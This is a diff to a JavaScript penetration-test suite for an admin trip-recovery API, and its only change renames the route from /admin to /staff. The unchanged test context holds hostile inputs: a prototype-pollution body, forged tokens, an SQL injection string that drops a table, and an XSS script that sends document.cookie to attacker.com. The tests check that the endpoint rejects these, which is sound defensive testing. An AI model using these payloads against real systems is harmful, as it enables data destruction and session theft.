@@ -104,7 +104,7 @@ describe('Admin Recovery — Adversarial Penetration Tests (ADM-029)', () => {
       const rawPayload = `{"rescueDriverId": "${validRescueDriverId}", "__proto__": {"polluted": true}}`;
 
       const response = await request(app)
-        .post(`/api/v1/admin/trips/${validParentTripId}/recover`)
+        .post(`/api/v1/staff/trips/${validParentTripId}/recover`)
         .set('Authorization', `Bearer ${adminToken}`)
         .set('Content-Type', 'application/json')
         .send(rawPayload);
@@ -116,7 +116,7 @@ describe('Admin Recovery — Adversarial Penetration Tests (ADM-029)', () => {
 
     it('should reject mass assignment attempts injecting unexpected fields', async () => {
       const response = await request(app)
-        .post(`/api/v1/admin/trips/${validParentTripId}/recover`)
+        .post(`/api/v1/staff/trips/${validParentTripId}/recover`)
         .set('Authorization', `Bearer ${adminToken}`)
         .send({
           rescueDriverId: validRescueDriverId,
@@ -134,7 +134,7 @@ describe('Admin Recovery — Adversarial Penetration Tests (ADM-029)', () => {
   describe('Suite 2: Authentication & RBAC Penetration Vectors', () => {
     it('should reject malformed Bearer tokens with 401', async () => {
       const response = await request(app)
-        .post(`/api/v1/admin/trips/${validParentTripId}/recover`)
+        .post(`/api/v1/staff/trips/${validParentTripId}/recover`)
         .set('Authorization', 'Bearer not.a.valid.jwt.token')
         .send({ rescueDriverId: validRescueDriverId });
 
@@ -150,7 +150,7 @@ describe('Admin Recovery — Adversarial Penetration Tests (ADM-029)', () => {
       );
 
       const response = await request(app)
-        .post(`/api/v1/admin/trips/${validParentTripId}/recover`)
+        .post(`/api/v1/staff/trips/${validParentTripId}/recover`)
         .set('Authorization', `Bearer ${forgedToken}`)
         .send({ rescueDriverId: validRescueDriverId });
 
@@ -166,7 +166,7 @@ describe('Admin Recovery — Adversarial Penetration Tests (ADM-029)', () => {
       );
 
       const response = await request(app)
-        .post(`/api/v1/admin/trips/${validParentTripId}/recover`)
+        .post(`/api/v1/staff/trips/${validParentTripId}/recover`)
         .set('Authorization', `Bearer ${expiredToken}`)
         .send({ rescueDriverId: validRescueDriverId });
 
@@ -180,7 +180,7 @@ describe('Admin Recovery — Adversarial Penetration Tests (ADM-029)', () => {
       const sqlPayload = "'; DROP TABLE trips; SELECT * FROM users WHERE '1'='1";
 
       const response = await request(app)
-        .post(`/api/v1/admin/trips/${validParentTripId}/recover`)
+        .post(`/api/v1/staff/trips/${validParentTripId}/recover`)
         .set('Authorization', `Bearer ${adminToken}`)
         .send({
           rescueDriverId: validRescueDriverId,
@@ -203,7 +203,7 @@ describe('Admin Recovery — Adversarial Penetration Tests (ADM-029)', () => {
       const xssPayload = '<script>window.location="http://attacker.com/steal?cookie="+document.cookie</script>';
 
       const response = await request(app)
-        .post(`/api/v1/admin/trips/${validParentTripId}/recover`)
+        .post(`/api/v1/staff/trips/${validParentTripId}/recover`)
         .set('Authorization', `Bearer ${adminToken}`)
         .send({
           rescueDriverId: validRescueDriverId,
@@ -224,7 +224,7 @@ describe('Admin Recovery — Adversarial Penetration Tests (ADM-029)', () => {
   describe('Suite 4: Zero Credential & Secret Leakage Defense', () => {
     it('should ensure soft-reject response JSON contains zero passwords, hashes, tokens or OTPs', async () => {
       const response = await request(app)
-        .post(`/api/v1/admin/trips/${validParentTripId}/recover`)
+        .post(`/api/v1/staff/trips/${validParentTripId}/recover`)
         .set('Authorization', `Bearer ${adminToken}`)
         .send({ rescueDriverId: validRescueDriverId });
 
@@ -243,17 +243,17 @@ describe('Admin Recovery — Adversarial Penetration Tests (ADM-029)', () => {
   });
 
   describe('Suite 5: Disallowed HTTP Methods & State Immutability', () => {
-    it('should reject GET requests on /api/v1/admin/trips/:id/recover', async () => {
+    it('should reject GET requests on /api/v1/staff/trips/:id/recover', async () => {
       const response = await request(app)
-        .get(`/api/v1/admin/trips/${validParentTripId}/recover`)
+        .get(`/api/v1/staff/trips/${validParentTripId}/recover`)
         .set('Authorization', `Bearer ${adminToken}`);
 
       expect([404, 405]).toContain(response.status);
     });
 
-    it('should reject DELETE requests on /api/v1/admin/trips/:id/recover', async () => {
+    it('should reject DELETE requests on /api/v1/staff/trips/:id/recover', async () => {
       const response = await request(app)
-        .delete(`/api/v1/admin/trips/${validParentTripId}/recover`)
+        .delete(`/api/v1/staff/trips/${validParentTripId}/recover`)
         .set('Authorization', `Bearer ${adminToken}`);
 
       expect([404, 405]).toContain(response.status);
